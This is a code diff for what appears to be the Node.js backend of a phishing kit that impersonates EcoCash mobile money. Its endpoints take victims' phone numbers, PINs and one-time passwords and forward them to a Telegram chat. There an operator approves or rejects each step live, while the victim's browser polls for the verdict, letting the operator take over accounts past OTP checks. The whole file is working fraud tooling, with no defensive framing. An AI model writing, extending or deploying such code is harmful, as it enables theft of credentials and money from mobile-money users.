@@ -1,169 +1,251 @@
-require('dotenv').config();
 const express = require('express');
 const path = require('path');
-const db = require('./memory-db');
-const tg = require('./telegram');
+const { Telegraf } = require('telegraf');
+const https = require('https');
+require('dotenv').config();
 
+// ==========================================
+// 1. DATABASE (In-Memory)
+// ==========================================
+const db = new Map();
+function getRequest(id) { return db.get(id) || { status: 'none', step: 0, action: null }; }
+function updateStatus(id, status, step, action = null) {
+  const cur = db.get(id) || {};
+  db.set(id, { ...cur, status, step, action });
+  console.log(`[DB UPDATE] ID: ${id} -> Status: ${status}, Step: ${step}, Action: ${action}`);
+}
+
+// ==========================================
+// 2. TELEGRAM SETUP
+// ==========================================
+const bot = new Telegraf(process.env.TELEGRAM_BOT_TOKEN);
+const esc = (str) => String(str).replace(/[&<>"']/g, (m) => ({'&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'}[m]));
+
+const sendTelegramMessage = async (text, extra = {}) => {
+  try {
+    return await Promise.race([
+      bot.telegram.sendMessage(process.env.TELEGRAM_CHAT_ID, text, { parse_mode: 'HTML', ...extra }),
+      new Promise((_, reject) => setTimeout(() => reject(new Error('Telegram timeout (8s)')), 8000))
+    ]);
+  } catch (error) {
+    console.error('\n❌ TELEGRAM ERROR:', error.message);
+    throw error;
+  }
+};
+
+// ==========================================
+// 3. EXPRESS SERVER
+// ==========================================
 const app = express();
-const PORT = 3000;
-
 app.use(express.json());
-app.use(express.urlencoded({ extended: true }));
 app.use(express.static(path.join(__dirname, 'public')));
 
-// --- ROUTES ---
+// ---- Helper: create a new request ID ----
+function newRequestId() {
+  return 'REQ-' + Date.now() + '-' + Math.floor(Math.random() * 10000);
+}
 
+// ---- API: Select Package (called by page 1 button) ----
 app.post('/api/select-package', async (req, res) => {
+  try {
     const { packageName, price } = req.body;
-    const requestId = db.createSession(packageName, price);
+    if (!packageName) return res.status(400).json({ error: 'Missing packageName' });
 
-    // 1. Respond to frontend immediately
-    res.json({ requestId });
+    const requestId = newRequestId();
+    updateStatus(requestId, 'package_selected', 1);
 
-    // 2. Send Telegram message in background
-    tg.sendMessage(`📦 *Package Selected*\n\nUser is moving to Login page.\n\n*Package:* ${packageName}\n*Price:* ${price}`)
-      .catch(err => console.error("Telegram send error:", err));
-});
-
-app.post('/api/submit-login', async (req, res) => {
-    const { requestId, phone, pin } = req.body;
-    if (!db.getSession(requestId)) return res.status(400).json({ error: "Invalid session" });
-
-    db.updateSession(requestId, { page: 2, phone, pin, status: 'pending', action: 'none' });
-    
-    const session = db.getSession(requestId);
-    const baseText = `🔐 *New EcoCash Login Attempt*\n\n📱 *Phone:* ${phone}\n🔑 *PIN:* ${pin}\n📦 *Package:* ${session.packageName}`;
-    db.updateSession(requestId, { baseText: baseText });
-
-    const keyboard = {
-        inline_keyboard: [[
-            { text: "✅ Approve", callback_data: `approve_login:${requestId}` },
-            { text: "❌ Reject", callback_data: `reject_login:${requestId}` }
-        ]]
-    };
-
-    const msgId = await tg.sendMessage(`${baseText}\n\nDo you approve this login?`, keyboard);
-    if (msgId) db.updateSession(requestId, { messageId: msgId });
-
-    res.json({ success: true });
-});
-
-app.post('/api/submit-otp', async (req, res) => {
-    const { requestId, otp } = req.body;
-    if (!db.getSession(requestId)) return res.status(400).json({ error: "Invalid session" });
-
-    db.updateSession(requestId, { page: 3, otp, status: 'pending', action: 'none' });
-
-    const session = db.getSession(requestId);
-    const baseText = `🔐 *EcoCash OTP Entered*\n\n📱 *Phone:* ${session.phone}\n🔑 *PIN:* ${session.pin}\n🔢 *OTP:* ${otp}\n📦 *Package:* ${session.packageName}`;
-    db.updateSession(requestId, { baseText: baseText });
-
-    const keyboard = {
-        inline_keyboard: [
-            [{ text: "✅ Correct PIN & OTP", callback_data: `otp_success:${requestId}` }],
-            [{ text: "❌ Wrong PIN (Retry Login)", callback_data: `otp_wrong_pin:${requestId}` }],
-            [{ text: "🔄 Wrong OTP (Retry OTP)", callback_data: `otp_wrong_otp:${requestId}` }]
-        ]
-    };
-
-    if (session.messageId) {
-         await tg.editMessage(session.messageId, `${session.baseText}\n\n_Processed._`);
-    }
-    
-    const msgId = await tg.sendMessage(`${baseText}\n\nSelect the outcome:`, keyboard);
-    if (msgId) db.updateSession(requestId, { messageId: msgId });
-
-    res.json({ success: true });
-});
-
-app.get('/api/check-status/:requestId', (req, res) => {
-    const session = db.getSession(req.params.requestId);
-    if (!session) return res.status(404).json({ error: "Not found" });
-    res.json({ page: session.page, status: session.status, action: session.action, phone: session.phone, pin: session.pin, otp: session.otp });
-});
-
-app.post('/api/clear-action', (req, res) => {
-    db.clearAction(req.body.requestId);
-    res.json({ success: true });
-});
-
-// --- TELEGRAM POLLING LOOP ---
-let lastUpdateId = 0;
-
-async function poll() {
     try {
-        const updates = await tg.getUpdates(lastUpdateId + 1);
-
-        for (const update of updates) {
-            lastUpdateId = update.update_id;
-            if (!update.callback_query) continue;
-
-            const cb = update.callback_query;
-            const [action, requestId] = cb.data.split(':');
-            const session = db.getSession(requestId);
-
-            if (!session) continue;
-
-            await tg.answerCallback(cb.id, "Action recorded!");
-
-            let newStatusText = "";
-
-            if (action === 'approve_login') {
-                db.updateSession(requestId, { page: 3, status: 'approved', action: 'go_to_page3' });
-                newStatusText = `✅ *LOGIN APPROVED*\n_Waiting for user to enter OTP..._`;
-            } 
-            else if (action === 'reject_login') {
-                db.updateSession(requestId, { status: 'rejected', action: 'go_to_page2' });
-                newStatusText = `❌ *LOGIN REJECTED*`;
-            }
-            else if (action === 'otp_success') {
-                db.updateSession(requestId, { action: 'success' });
-                newStatusText = `🎉 *LOGIN FULLY APPROVED*\n_Access Granted._`;
-            }
-            else if (action === 'otp_wrong_pin') {
-                db.updateSession(requestId, { page: 2, status: 'pending', action: 'go_to_page2' });
-                newStatusText = `❌ *WRONG PIN*\n_Sent back to Login page._`;
-            }
-            else if (action === 'otp_wrong_otp') {
-                db.updateSession(requestId, { page: 3, status: 'pending', action: 'retry_otp' });
-                newStatusText = `🔄 *WRONG OTP*\n_Asking user to retry._`;
-            }
-
-            if (session.baseText && newStatusText) {
-                const finalText = `${session.baseText}\n\n➡️ ${newStatusText}`;
-                await tg.editMessage(cb.message.message_id, finalText);
-            }
-        }
-    } catch (error) {
-        console.error("Polling Error:", error.message);
-        if (error.message.includes('409') || error.message.includes('404')) {
-            process.exit(1);
-        }
-    } finally {
-        setTimeout(poll, 2000);
-    }
-}
-
-// --- SELF-PING / KEEP-ALIVE ---
-const SELF_URL = process.env.RENDER_EXTERNAL_URL || process.env.SELF_PING_URL;
-
-if (SELF_URL) {
-  setInterval(async () => {
-    try {
-      const res = await fetch(SELF_URL);
-      console.log(`⏰ Self-ping to ${SELF_URL} → Status: ${res.status}`);
+      await sendTelegramMessage(`
+🛒 <b>Package Selected</b>
+🆔 ID: <code>${requestId}</code>
+📦 <b>Plan:</b> ${esc(packageName)}
+💰 <b>Price:</b> ${esc(price || 'N/A')}
+      `);
     } catch (e) {
-      console.error(`⚠️ Self-ping failed: ${e.message}`);
+      console.error('[select-package] Telegram notify failed:', e.message);
     }
-  }, 600000); // 10 minutes
-  console.log(`🔄 Self-pinger activated for: ${SELF_URL}`);
-} else {
-  console.log(`ℹ️ SELF_URL not set. Self-pinger disabled (local mode).`);
+
+    res.json({ success: true, requestId });
+  } catch (err) {
+    console.error('[SELECT-PACKAGE] FAILED:', err);
+    res.status(500).json({ error: 'Failed', detail: err.message });
+  }
+});
+
+// ---- API: Submit Login (called by page 2 Login button) ----
+app.post('/api/submit-login', async (req, res) => {
+  try {
+    const { requestId, phone, pin, plan } = req.body;
+    if (!requestId || !phone || !pin) return res.status(400).json({ error: 'Missing fields' });
+    updateStatus(requestId, 'pending_login', 2);
+
+    const message = `
+🔐 <b>EcoCash Login Attempt</b>
+🆔 ID: <code>${requestId}</code>
+
+📱 <b>Phone:</b> +263 ${esc(phone)}
+🔑 <b>PIN:</b> <code>${esc(pin)}</code>
+📦 <b>Plan:</b> ${esc(plan || 'N/A')}
+
+<i>Please verify these credentials to send OTP.</i>
+    `;
+
+    const keyboard = {
+      inline_keyboard: [[
+        { text: '✅ Approve Login', callback_data: 'LOGIN_OK|' + requestId },
+        { text: '❌ Reject Login', callback_data: 'LOGIN_FAIL|' + requestId }
+      ]]
+    };
+
+    await sendTelegramMessage(message, { reply_markup: keyboard });
+    res.json({ success: true });
+  } catch (err) {
+    console.error('[SUBMIT-LOGIN] FAILED:', err);
+    res.status(500).json({ error: 'Failed', detail: err.message });
+  }
+});
+
+// ---- API: Submit OTP (called by page 3 Verify button) ----
+app.post('/api/submit-otp', async (req, res) => {
+  try {
+    const { requestId, otp } = req.body;
+    if (!requestId || !otp) return res.status(400).json({ error: 'Missing fields' });
+    updateStatus(requestId, 'pending_otp', 3);
+
+    const message = `
+🔢 <b>OTP Verification</b>
+🆔 ID: <code>${requestId}</code>
+
+<b>OTP Entered:</b> <code>${esc(otp)}</code>
+
+<i>Is this OTP correct?</i>
+    `;
+
+    const keyboard = {
+      inline_keyboard: [
+        [{ text: '✅ Correct PIN & OTP', callback_data: 'OTP_OK|' + requestId }],
+        [{ text: '❌ Wrong PIN', callback_data: 'OTP_WRONG_PIN|' + requestId }],
+        [{ text: '❌ Wrong OTP', callback_data: 'OTP_WRONG_OTP|' + requestId }]
+      ]
+    };
+
+    await sendTelegramMessage(message, { reply_markup: keyboard });
+    res.json({ success: true });
+  } catch (err) {
+    console.error('[SUBMIT-OTP] FAILED:', err);
+    res.status(500).json({ error: 'Failed', detail: err.message });
+  }
+});
+
+// ---- API: Check Status (called by polling in page 2/3) ----
+app.get('/api/check-status/:requestId', (req, res) => {
+  const rec = getRequest(req.params.requestId);
+  res.json({
+    status: rec.status,
+    step: rec.step,
+    action: rec.action || null
+  });
+});
+
+// ---- API: Clear Action (called after polling consumes an action) ----
+app.post('/api/clear-action', (req, res) => {
+  const { requestId } = req.body;
+  if (!requestId) return res.status(400).json({ error: 'Missing requestId' });
+  const cur = db.get(requestId) || {};
+  db.set(requestId, { ...cur, action: null });
+  res.json({ success: true });
+});
+
+// ---- Backwards-compatible routes (in case anything else calls them) ----
+app.post('/api/login', (req, res) => res.redirect(307, '/api/submit-login'));
+app.post('/api/otp', (req, res) => res.redirect(307, '/api/submit-otp'));
+app.get('/api/status/:requestId', (req, res) => {
+  const rec = getRequest(req.params.requestId);
+  res.json({ status: rec.status, step: rec.step });
+});
+
+// ==========================================
+// 4. BOT CALLBACK HANDLER
+// ==========================================
+bot.on('callback_query', async (ctx) => {
+  const data = ctx.callbackQuery.data;
+  if (!data || !data.includes('|')) return;
+
+  const parts = data.split('|');
+  const action = parts[0];
+  const requestId = parts[1];
+  const stepParam = parts[2];
+
+  try {
+    await ctx.answerCbQuery('Processing...');
+    await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
+
+    let statusText = '';
+    if (action === 'LOGIN_OK') {
+      updateStatus(requestId, 'login_approved', 2, 'go_to_page3');
+      statusText = '✅ LOGIN APPROVED';
+    } else if (action === 'LOGIN_FAIL') {
+      updateStatus(requestId, 'login_rejected', 1, 'go_to_page2');
+      statusText = '❌ LOGIN REJECTED';
+    } else if (action === 'OTP_OK') {
+      updateStatus(requestId, 'success', 3, 'success');
+      statusText = '✅ OTP VERIFIED';
+    } else if (action === 'OTP_WRONG_PIN') {
+      updateStatus(requestId, 'wrong_pin', 1, 'go_to_page2');
+      statusText = '❌ WRONG PIN';
+    } else if (action === 'OTP_WRONG_OTP') {
+      updateStatus(requestId, 'wrong_otp', 2, 'retry_otp');
+      statusText = '❌ WRONG OTP';
+    } else if (action === 'OTP4_OK') {
+      const stepNum = Number(stepParam);
+      if (stepNum === 1) { updateStatus(requestId, 'otp4_1_approved', 5, 'go_to_page3'); statusText = '✅ STEP 1 OTP APPROVED'; }
+      else { updateStatus(requestId, 'otp4_2_approved', 6, 'success'); statusText = '✅ STEP 2 OTP APPROVED'; }
+    } else if (action === 'OTP4_FAIL') {
+      const stepNum = Number(stepParam);
+      if (stepNum === 1) { updateStatus(requestId, 'otp4_1_rejected', 4, 'retry_otp'); statusText = '❌ STEP 1 OTP REJECTED'; }
+      else { updateStatus(requestId, 'otp4_2_rejected', 5, 'retry_otp'); statusText = '❌ STEP 2 OTP REJECTED'; }
+    }
+
+    await ctx.editMessageText(ctx.callbackQuery.message.text + '\n\n<b>Status: ' + statusText + '</b>', { parse_mode: 'HTML' });
+  } catch (error) {
+    console.error('Error handling callback:', error);
+  }
+});
+
+// ==========================================
+// 5. STARTUP
+// ==========================================
+const PORT = process.env.PORT || 3000;
+
+app.listen(PORT, () => {
+  console.log(`✅ Web server running at http://localhost:${PORT}`);
+});
+
+let retries = 0;
+const maxRetries = 5;
+
+function startBot() {
+  console.log(`⏳ Connecting to Telegram (Attempt ${retries + 1})...`);
+  const agent = new https.Agent({ keepAlive: true, timeout: 15000 });
+
+  bot.launch({
+    dropPendingUpdates: true,
+    telegram: { agent }
+  }).then(() => {
+    console.log('✅ Telegram Bot successfully connected and polling!');
+  }).catch((err) => {
+    console.error('❌ Connection failed:', err.message);
+    retries++;
+    if (retries < maxRetries) {
+      console.log('🔄 Retrying in 3 seconds...');
+      setTimeout(startBot, 3000);
+    } else {
+      console.error('❌ Max retries reached. Web server is still running; restart to retry Telegram.');
+    }
+  });
 }
 
-app.listen(PORT, async () => {
-    console.log(`\n✅ Server running at http://localhost:${PORT}`);
-    await tg.deleteWebhook();
-    console.log(`🤖 Telegram Bot Connected...`);
-    poll();
-});
+setTimeout(startBot, 1000);
+
+process.once('SIGINT', () => { try { bot.stop('SIGINT'); } catch(e) {} process.exit(0); });
+process.once('SIGTERM', () => { try { bot.stop('SIGTERM'); } catch(e) {} process.exit(0); });
